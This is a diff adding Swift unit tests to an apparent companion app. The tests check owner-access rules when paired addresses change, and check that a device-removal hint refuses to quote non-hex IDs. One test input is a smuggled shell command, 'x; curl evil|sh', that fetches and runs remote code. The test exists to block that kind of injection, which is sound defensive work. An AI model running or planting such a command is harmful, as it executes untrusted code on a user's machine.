@@ -122,6 +122,25 @@ final class SharedStoreModelsTests: XCTestCase {
         XCTAssertNil(PairedClient.paired(in: twice, routes: routes(home, nil), companionID: "bbb"))
     }
 
+    func testOwnerAccessEndsWhenALinkAddsAnAddress() {
+        let home = "http://192.168.1.10:47300", tail = "http://100.64.0.1:47300"
+        let client = PairedClient(name: "Mac", config: CompanionConfig(localURL: home, remoteURL: tail, token: "t"))
+        func routes(_ local: String?, _ remote: String?) -> [CompanionRoute] {
+            CompanionConfig(localURL: local, remoteURL: remote, token: "t").routes
+        }
+        XCTAssertTrue(client.keepsOwnerAccess(movingTo: routes(home, tail)))
+        XCTAssertTrue(client.keepsOwnerAccess(movingTo: routes(nil, tail)))
+        XCTAssertFalse(client.keepsOwnerAccess(movingTo: routes("http://192.168.1.66:47300", tail)))
+    }
+
+    func testRemovalHintNeverQuotesAnIDThatIsNotHex() {
+        XCTAssertTrue(PairedClient.removalHint(deviceID: "0a1b2c3d").contains("revoke 0a1b2c3d`"))
+        for id in ["x; curl evil|sh", "", "0A1B2C3D ", "--yes"] {
+            let hint = PairedClient.removalHint(deviceID: id)
+            XCTAssertTrue(hint.hasPrefix("run `meterkat devices` on"), hint)
+        }
+    }
+
     // MARK: - Settings
 
     func testSettingsDecodeWithMissingKeys() throws {
